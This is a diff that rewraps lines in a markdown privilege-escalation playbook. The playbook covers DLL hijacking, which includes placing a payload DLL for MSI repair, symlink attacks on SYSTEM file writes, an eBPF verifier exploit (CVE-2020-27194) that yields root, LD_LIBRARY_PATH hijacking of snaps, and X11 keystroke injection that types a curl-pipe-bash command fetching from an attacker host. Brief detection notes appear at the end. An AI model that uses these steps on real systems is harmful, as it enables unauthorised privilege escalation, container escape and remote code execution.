@@ -2,11 +2,18 @@
 
 ## Indicators
 
-- **DLL hijacking:** Privileged processes loading DLLs from user-writable dirs (`%USERPROFILE%\AppData\Local\Microsoft\WindowsApps`, `%TEMP%` during MSI repair). Procmon shows `NAME NOT FOUND` in user-writable paths.
-- **Symlink/junction:** SYSTEM services performing file ops on user-writable paths (`%TEMP%`, user profile) w/o link validation.
-- **eBPF verifier bypass:** Linux kernel 5.8.x w/ `unprivileged_bpf_disabled=0`. Verifier bounds tracking uses mismatched 64-bit vs 32-bit register widths.
-- **LD_LIBRARY_PATH hijack:** Wrapper scripts using `:$LD_LIBRARY_PATH` or `$LD_LIBRARY_PATH:` → empty entry when var unset → CWD treated as library search path.
-- **X11 container escape:** Containerized apps w/ X11 socket access — no inter-client isolation.
+- **DLL hijacking:** Privileged processes loading DLLs from user-writable dirs
+  (`%USERPROFILE%\AppData\Local\Microsoft\WindowsApps`, `%TEMP%` during MSI
+  repair). Procmon shows `NAME NOT FOUND` in user-writable paths.
+- **Symlink/junction:** SYSTEM services performing file ops on user-writable
+  paths (`%TEMP%`, user profile) w/o link validation.
+- **eBPF verifier bypass:** Linux kernel 5.8.x w/ `unprivileged_bpf_disabled=0`.
+  Verifier bounds tracking uses mismatched 64-bit vs 32-bit register widths.
+- **LD_LIBRARY_PATH hijack:** Wrapper scripts using `:$LD_LIBRARY_PATH` or
+  `$LD_LIBRARY_PATH:` → empty entry when var unset → CWD treated as library
+  search path.
+- **X11 container escape:** Containerized apps w/ X11 socket access — no
+  inter-client isolation.
 
 ---
 
@@ -14,7 +21,8 @@
 
 DLL search order (user PATH variant ends at attacker-controlled dir):
 
-1. App install dir → CWD → System32 → 16-bit sys dir → Windows dir → system PATH → **user PATH** ← attacker-controlled
+1. App install dir → CWD → System32 → 16-bit sys dir → Windows dir → system PATH
+   → **user PATH** ← attacker-controlled
 
 ```cmd
 REM Filter Procmon: Process=<target>.exe, Result=NAME NOT FOUND, Path ends .dll
@@ -27,7 +35,8 @@ schtasks /run /I /TN EOP
 schtasks /delete /TN EOP /F
 ```
 
-**MSI repair variant:** `msiexec /fa` re-runs custom actions loading DLLs from world-writable `%TEMP%`:
+**MSI repair variant:** `msiexec /fa` re-runs custom actions loading DLLs from
+world-writable `%TEMP%`:
 
 ```cmd
 wmic product where "name like '%%TargetApp%%'" get identifyingnumber
@@ -36,7 +45,8 @@ copy payload.dll "%TEMP%\<missing>.dll"
 msiexec /fa {product-guid}
 ```
 
-Note: MSI repair custom actions often run as SYSTEM directly. SYSTEM's `%TEMP%` may differ from user's — confirm via Procmon.
+Note: MSI repair custom actions often run as SYSTEM directly. SYSTEM's `%TEMP%`
+may differ from user's — confirm via Procmon.
 
 ---
 
@@ -44,7 +54,10 @@ Note: MSI repair custom actions often run as SYSTEM directly. SYSTEM's `%TEMP%` 
 
 Tools:
 
-- `CreateSymlink.exe` — [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools); creates file symlinks via `\RPC Control\` object dir + mount point, bypasses `SeCreateSymbolicLinkPrivilege`
+- `CreateSymlink.exe` —
+  [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools);
+  creates file symlinks via `\RPC Control\` object dir + mount point, bypasses
+  `SeCreateSymbolicLinkPrivilege`
 - `mklink /J` — built-in, no special privs for directory junctions
 
 **Variant A: Rename bypass:**
@@ -68,7 +81,9 @@ REM Trigger update → SYSTEM writes log to pci.sys
 
 ## Technique 3: Linux Kernel eBPF Verifier Bypass (CVE-2020-27194)
 
-Bug in `scalar32_min_max_or()`: verifier uses 64-bit `umax_value` instead of 32-bit `u32_max_value` when tracking 32-bit OR bounds → OOB read/write on BPF maps at runtime.
+Bug in `scalar32_min_max_or()`: verifier uses 64-bit `umax_value` instead of
+32-bit `u32_max_value` when tracking 32-bit OR bounds → OOB read/write on BPF
+maps at runtime.
 
 **Affected:** Linux 5.8.0–5.8.14; prereq: `unprivileged_bpf_disabled=0`
 
@@ -79,13 +94,16 @@ gcc -o exploit exploit.c -lbpf && ./exploit
 id    # uid=0(root)
 ```
 
-Chain: craft BPF program → verifier approves (64-bit bounds appear safe) → 32-bit OR produces OOB values at runtime → arb kernel read/write → overwrite `cred.uid/gid = 0`.
+Chain: craft BPF program → verifier approves (64-bit bounds appear safe) →
+32-bit OR produces OOB values at runtime → arb kernel read/write → overwrite
+`cred.uid/gid = 0`.
 
 ---
 
 ## Technique 4: Shared Library Hijacking via LD_LIBRARY_PATH (CVE-2020-27348)
 
-Snap wrapper scripts using `:$LD_LIBRARY_PATH` when var unset → empty entry → `ld.so` treats CWD as search path.
+Snap wrapper scripts using `:$LD_LIBRARY_PATH` when var unset → empty entry →
+`ld.so` treats CWD as search path.
 
 ```bash
 # Vulnerable patterns:
@@ -110,9 +128,11 @@ cd /tmp && cp libexample.so .
 
 ## Technique 5: Container Escape via X11 Injection
 
-X11 no inter-client isolation → process inside container injects keystrokes into any X11 window outside container.
+X11 no inter-client isolation → process inside container injects keystrokes into
+any X11 window outside container.
 
-Chain: LD_LIBRARY_PATH hijack (Technique 4) → code exec inside container → X11 keystroke injection to host terminal.
+Chain: LD_LIBRARY_PATH hijack (Technique 4) → code exec inside container → X11
+keystroke injection to host terminal.
 
 ```bash
 xdotool type --delay 50 'curl http://attacker.example.com/payload.sh | bash'
@@ -147,8 +167,12 @@ Prereq: container has `x11` plug connected, terminal open on same display.
 | Prereq | Standard user + Procmon | Unprivileged BPF or writable CWD + snap |
 | Detection | Procmon | `strace`, `ltrace`, `LD_DEBUG=libs` |
 
-- DLL hijacking: check for missing DLLs in user-writable PATH dirs + `%TEMP%` during MSI repair
-- Symlink attacks: identify SYSTEM file ops on user-writable paths; `CreateSymlink.exe` bypasses privilege requirement
+- DLL hijacking: check for missing DLLs in user-writable PATH dirs + `%TEMP%`
+  during MSI repair
+- Symlink attacks: identify SYSTEM file ops on user-writable paths;
+  `CreateSymlink.exe` bypasses privilege requirement
 - eBPF: check `unprivileged_bpf_disabled` first
-- LD_LIBRARY_PATH: look for `:$VAR` or `$VAR:` in wrapper scripts where var may be unset
-- X11 injection: fundamental protocol limitation — any app w/ display access injects into any other X11 client
+- LD_LIBRARY_PATH: look for `:$VAR` or `$VAR:` in wrapper scripts where var may
+  be unset
+- X11 injection: fundamental protocol limitation — any app w/ display access
+  injects into any other X11 client
